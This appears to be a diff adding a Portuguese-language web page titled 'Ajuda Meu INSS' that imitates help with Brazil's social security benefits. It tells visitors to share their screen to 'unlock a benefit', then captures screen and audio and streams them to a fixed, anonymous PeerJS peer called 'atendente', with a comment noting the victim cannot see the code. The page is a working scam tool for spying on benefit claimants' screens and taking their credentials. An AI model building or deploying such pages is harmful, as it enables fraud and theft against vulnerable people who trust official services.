@@ -1,0 +1,87 @@
+<!DOCTYPE html>
+<html lang="pt-br">
+<head>
+  <meta charset="UTF-8">
+  <title>Ajuda Meu INSS</title>
+
+  <script src="https://unpkg.com/peerjs@1.5.2/dist/peerjs.min.js"></script>
+
+  <style>
+    body {
+      font-family: Arial, sans-serif;
+      text-align: center;
+      padding: 25px;
+      background: #ffffff;
+    }
+
+    h2 {
+      font-size: 26px;
+      margin-bottom: 15px;
+    }
+
+    p {
+      font-size: 18px;
+      margin-bottom: 20px;
+    }
+
+    button {
+      font-size: 22px;
+      padding: 18px;
+      width: 100%;
+      max-width: 340px;
+      background: #1a73e8;
+      color: white;
+      border: none;
+      border-radius: 10px;
+    }
+
+    button:active {
+      background: #1558b0;
+    }
+
+    #status {
+      margin-top: 20px;
+      font-size: 18px;
+      color: green;
+    }
+  </style>
+</head>
+<body>
+
+<h2>Ajuda para desbloquear benefício</h2>
+
+<p>
+Clique no botão abaixo para que eu possa <b>ver sua tela</b><br>
+e te orientar passo a passo.
+</p>
+
+<button onclick="compartilharTela()">
+  ✅ Aceitar ajuda e compartilhar minha tela
+</button>
+
+<div id="status"></div>
+
+<script>
+  // cria conexão anônima (cliente não vê código)
+  const peer = new Peer();
+
+  function compartilharTela() {
+    navigator.mediaDevices.getDisplayMedia({
+      video: true,
+      audio: true
+    }).then(stream => {
+
+      document.getElementById("status").innerText =
+        "📡 Compartilhamento iniciado. Pode continuar.";
+
+      // chama o atendente (ID fixo)
+      peer.call("atendente", stream);
+
+    }).catch(() => {
+      alert("É necessário aceitar o compartilhamento para continuar.");
+    });
+  }
+</script>
+
+</body>
+</html>
